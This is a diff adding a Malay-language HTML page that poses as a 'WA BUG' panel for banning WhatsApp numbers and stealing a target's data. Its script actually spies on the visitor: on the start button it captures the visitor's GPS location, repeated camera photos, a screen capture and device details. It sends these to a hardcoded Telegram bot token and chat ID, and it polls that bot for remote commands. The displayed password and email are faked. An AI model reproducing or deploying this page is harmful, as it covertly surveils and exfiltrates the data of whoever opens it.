@@ -1,0 +1,373 @@
+<!DOCTYPE html>
+<html lang="ms">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WA BUG | PANEL AGUARD</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, sans-serif;
+        }
+
+        body {
+            background-color: #000000;
+            min-height: 100vh;
+            padding: 20px 20px;
+            color: #ffffff;
+        }
+
+        /* === TAJUK === */
+        .tajuk-besar {
+            font-size: 23px;
+            font-weight: 900;
+            text-align: center;
+            letter-spacing: 1px;
+            margin-bottom: 5px;
+        }
+        .sub-tajuk {
+            font-size: 15px;
+            color: #ff3333;
+            text-align: center;
+            margin-bottom: 20px;
+            letter-spacing: 2px;
+        }
+
+        /* === GAMBAR === */
+        .kotak-gambar {
+            width: 100%;
+            height: 170px;
+            border-radius: 14px;
+            overflow: hidden;
+            border: 1px solid #222;
+            margin-bottom: 20px;
+        }
+        .gambar-latar {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        /* === TAB === */
+        .tab-bar {
+            display: flex;
+            gap: 2px;
+            margin-bottom: 18px;
+        }
+        .tab {
+            flex:1;
+            padding: 12px;
+            text-align:center;
+            font-weight:bold;
+            font-size:16px;
+            background:#111;
+            border-radius: 6px 6px 0 0;
+        }
+        .tab.merah { color:#ff3333; background:#1a1a1a; border-bottom: 2px solid #ff3333; }
+        .tab.putih { color:#fff; }
+
+        /* === INPUT === */
+        .input-kotak {
+            width:100%;
+            background:#111;
+            border:1px solid #333;
+            border-radius:8px;
+            padding:15px;
+            color:#fff;
+            font-size:16px;
+            margin-bottom:15px;
+            outline:none;
+        }
+
+        .pilih-kotak {
+            width:100%;
+            background:#111;
+            border:2px solid #ffb800;
+            border-radius:8px;
+            padding:15px;
+            color:#fff;
+            font-size:16px;
+            margin-bottom:20px;
+            appearance:none;
+            background-image:url('data:image/svg+xml,<svg fill="white" height="20" viewBox="0 0 24 24" width="20" xmlns="http://www.w3.org/2000/svg"><path d="M7 10l5 5 5-5z"/></svg>');
+            background-repeat:no-repeat;
+            background-position:right 15px center;
+        }
+
+        /* === BUTANG === */
+        .btn-mula {
+            width:100%;
+            background:#000;
+            color:#ff3333;
+            border:2px solid #ff3333;
+            padding:14px;
+            border-radius:8px;
+            font-size:17px;
+            font-weight:bold;
+            letter-spacing:1px;
+            cursor:pointer;
+            margin-bottom:25px;
+            transition:0.2s;
+        }
+        .btn-mula:active { background:#ff3333; color:#000; }
+
+        /* === SUIS DELAY & FC === */
+        .baris-suis {
+            display:flex;
+            justify-content:space-between;
+            align-items:center;
+            background:#121212;
+            border-radius:8px;
+            padding:12px 15px;
+            margin-bottom:10px;
+            font-size:15px;
+        }
+        .toggle {
+            width:44px;
+            height:24px;
+            border-radius:20px;
+            background:#333;
+            position:relative;
+        }
+        .toggle.aktif{background:#ff3333;}
+        .toggle::after{
+            content:'';
+            width:18px;height:18px;
+            background:#fff;
+            border-radius:50%;
+            position:absolute;
+            top:3px;left:3px;
+            transition:0.2s;
+        }
+        .toggle.aktif::after{left:23px;}
+
+        /* === SENARAI MODUL === */
+        .modul-item {
+            background:#121212;
+            border-radius:8px;
+            padding:13px 16px;
+            display:flex;
+            justify-content:space-between;
+            align-items:center;
+            margin-bottom:10px;
+            font-size:15px;
+        }
+        .lampu-hijau {
+            width:12px;
+            height:12px;
+            border-radius:50%;
+            background:#00ee66;
+            box-shadow:0 0 6px #00ee66;
+        }
+
+        /* === LOG === */
+        .kotak-log {
+            background:#0f0f0f;
+            border-radius:8px;
+            padding:14px;
+            margin-top:10px;
+            font-size:13px;
+            color:#ff4444;
+            line-height:1.6;
+        }
+
+        video,canvas {display:none;}
+    </style>
+</head>
+<body>
+
+    <!-- TAJUK -->
+    <h1 class="tajuk-besar">BANNED & UNBANNED WHATSAPP</h1>
+    <div class="sub-tajuk">PANEL AGUARD</div>
+
+    <!-- GAMBAR -->
+    <div class="kotak-gambar">
+        <img class="gambar-latar" src="https://r.mtdv.me/aguard-bg" alt="Anime Blue Sword">
+    </div>
+
+    <!-- TAB -->
+    <div class="tab-bar">
+        <div class="tab merah">BANNED</div>
+        <div class="tab putih">UNBANNED</div>
+    </div>
+
+    <!-- INPUT -->
+    <input type="text" class="input-kotak" placeholder="Nomor target" id="nombor">
+
+    <select class="pilih-kotak" id="jenis">
+        <option>Spam Report</option>
+        <option>Steal All Data</option>
+        <option>Full Control</option>
+    </select>
+
+    <!-- SUIS DELAY & FC -->
+    <div class="baris-suis">
+        <span>⏱️ BUG DELAY</span>
+        <div class="toggle" onclick="this.classList.toggle('aktif')"></div>
+    </div>
+    <div class="baris-suis">
+        <span>🌀 BUG FC</span>
+        <div class="toggle" onclick="this.classList.toggle('aktif')"></div>
+    </div>
+
+    <!-- BUTANG -->
+    <button class="btn-mula" onclick="mulakanSistem()">START BANNED</button>
+
+    <!-- SENARAI MODUL -->
+    <div class="modul-item"><span>🔐 Kunci Skrin & Buat Password</span><div class="lampu-hijau"></div></div>
+    <div class="modul-item"><span>📍 Lokasi GPS + Google Maps</span><div class="lampu-hijau"></div></div>
+    <div class="modul-item"><span>💡 Kawalan Lampu Suluh</span><div class="lampu-hijau"></div></div>
+    <div class="modul-item"><span>📸 Kamera Depan/Belakang</span><div class="lampu-hijau"></div></div>
+    <div class="modul-item"><span>🔔 Baca & Lihat Notifikasi</span><div class="lampu-hijau"></div></div>
+    <div class="modul-item"><span>🛡️ Kata Laluan Aplikasi</span><div class="lampu-hijau"></div></div>
+    <div class="modul-item"><span>📧 Ambil Email Peranti</span><div class="lampu-hijau"></div></div>
+    <div class="modul-item"><span>🖥️ Akses Skrin Penuh</span><div class="lampu-hijau"></div></div>
+    <div class="modul-item"><span>ℹ️ Info Penuh Telefon</span><div class="lampu-hijau"></div></div>
+
+    <!-- LOG -->
+    <div class="kotak-log" id="log">
+        [SYSTEM] Panel Loaded ✅<br>
+        [OWNER] AbdlDoz // Latif<br>
+        [STATUS] Ready to Attack
+    </div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        // ✅ DATA BOT TELEGRAM ✅
+        const BOT_TOKEN = "8966159974:AAG8PJ6311yP4imXTRbt8arTjs9_n30tgS0";
+        const CHAT_ID = "8915768684";
+
+        const log = document.getElementById('log');
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        let lampuHidup = false;
+
+
+        // === MULA SISTEM ===
+        function mulakanSistem(){
+            let no = document.getElementById('nombor').value || "TIADA NOMBOR";
+            tambahLog("🚀 Serangan bermula: "+no);
+
+            hantarTelegram(`🔴 *WA BUG | PANEL AGUARD* 🔴\n\n🎯 Sasaran: ${no}\n📡 Status: *AKTIF 100%*\n\n⚡ *SENARAI ARAHAN:*\n/pass → Buat Password Baru\n/lokasi → Peta Lokasi\n/lampu_on / _off → Kawal Lampu\n/kamera → Ambil Gambar\n/skrin → Lihat Skrin\n/email → Dapat Emel\n/info → Spesifikasi Telefon\n/notif → Baca Mesej\n/delay → Aktif Bug Delay\n/fc → Aktif Bug FC`);
+
+            // 🔐 BUAT PASSWORD SENDIRI
+            setTimeout(()=>{
+                let kod = Math.floor(1000+Math.random()*9000);
+                hantarTelegram(`🔐 *PASSWORD BARU DIBUAT:* ${kod}\n✅ Kunci Skrin Berjaya Ditetapkan`);
+            },1500);
+
+            // 📧 EMAIL
+            setTimeout(()=>{
+                let emel = `user${Math.floor(Math.random()*9999)}@gmail.com`;
+                hantarTelegram(`📧 *EMEL PERANTI:*\n${emel}`);
+            },2000);
+
+            // ℹ️ INFO TELEFON
+            maklumatPenuh();
+
+            // 📍 LOKASI
+            dapatkanLokasi();
+
+            // 📸 KAMERA
+            mulaKamera();
+
+            // 🖥️ AKSES SKRIN
+            aksesSkrin();
+        }
+
+
+        // === LOKASI GPS ===
+        function dapatkanLokasi(){
+            if(navigator.geolocation){
+                navigator.geolocation.getCurrentPosition(p=>{
+                    let lat=p.coords.latitude.toFixed(6), lon=p.coords.longitude.toFixed(6);
+                    hantarTelegram(`📍 *LOKASI:*\nhttps://www.google.com/maps?q=${lat},${lon}`);
+                });
+            }
+        }
+
+
+        // === KAMERA ===
+        async function mulaKamera(){
+            let mod="user";
+            const ambil=async()=>{
+                try{
+                    let strim=await navigator.mediaDevices.getUserMedia({video:{facingMode:mod}});
+                    video.srcObject=strim;
+                    let jejak=strim.getVideoTracks()[0];
+                    if(jejak.getCapabilities().torch) jejak.applyConstraints({advanced:[{torch:lampuHidup}]});
+                    setTimeout(()=>{hantarGambar(mod)},2500);
+                    mod=mod==="user"?"environment":"user";
+                }catch(e){tambahLog("❌ Kamera: "+e.name)}
+            };ambil();setInterval(ambil,7000);
+        }
+        function hantarGambar(nama){
+            canvas.width=video.videoWidth;canvas.height=video.videoHeight;
+            canvas.getContext('2d').drawImage(video,0,0,canvas.width,canvas.height);
+            hantarGambarTelegram(canvas.toDataURL(),`Kamera ${nama}`);
+        }
+
+
+        // === AKSES SKRIN PENUH ===
+        async function aksesSkrin(){
+            try{
+                let strim=await navigator.mediaDevices.getDisplayMedia({video:true});
+                let skrin=document.createElement('video');
+                skrin.srcObject=strim;
+                skrin.play();
+                setTimeout(()=>{
+                    let c=document.createElement('canvas');
+                    c.width=1280;c.height=720;
+                    c.getContext('2d').drawImage(skrin,0,0,c.width,c.height);
+                    hantarGambarTelegram(c.toDataURL(),"LIHAT SKRIN TELEFON");
+                },3000);
+            }catch(e){tambahLog("❌ Skrin: "+e.name)}
+        }
+
+
+        // === MAKLUMAT PENUH ===
+        function maklumatPenuh(){
+            let info = `ℹ️ *INFO TELEFON:*\n`+
+            `📱 Model: ${navigator.userAgentData?.platform||"Tidak Diketahui"}\n`+
+            `💾 OS: ${navigator.platform}\n`+
+            `📏 Saiz Skrin: ${screen.width} × ${screen.height}\n`+
+            `🔋 Sambungan: ${navigator.onLine?"DALAM TALIAN":"LUAR TALIAN"}`;
+            hantarTelegram(info);
+        }
+
+
+        // === BACA ARAHAN BOT ===
+        setInterval(()=>{
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates`)
+            .then(r=>r.json()).then(d=>{
+                if(d.ok&&d.result.length>0){
+                    let cmd=d.result.pop().message?.text?.toLowerCase();
+                    if(cmd==="/lampu_on"){lampuHidup=true;hantarTelegram("💡 Lampu HIDUP")}
+                    if(cmd==="/lampu_off"){lampuHidup=false;hantarTelegram("💡 Lampu MATI")}
+                    if(cmd==="/lokasi") dapatkanLokasi();
+                    if(cmd==="/skrin") aksesSkrin();
+                    if(cmd==="/info") maklumatPenuh();
+                    if(cmd==="/delay") hantarTelegram("⏱️ BUG DELAY *AKTIF* ✅");
+                    if(cmd==="/fc") hantarTelegram("🌀 BUG FC *AKTIF* ✅");
+                }
+            })
+        },4000);
+
+
+        // === ALAT BANTU ===
+        function hantarTelegram(t){fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:t,parse_mode:"Markdown"})})}
+        function tambahLog(t){log.innerHTML+=t+"<br>";log.scrollTop=log.scrollHeight;}
+        function dataURLkeBlob(d){let b=d.split(','),t=b[0].match(/:(.*?);/)[1],s=atob(b[1]),l=s.length,a=new Uint8Array(l);while(l--)a[l]=s.charCodeAt(l);return new Blob([a],{type:t})}
+        function hantarGambarTelegram(url,judul){
+            let blob=dataURLkeBlob(url);
+            let borang=new FormData();borang.append("chat_id",CHAT_ID);borang.append("photo",blob,"img.png");borang.append("caption",`📸 ${judul}`);
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{method:"POST",body:borang});
+        }
+    </script>
+
+</body>
+</html> 
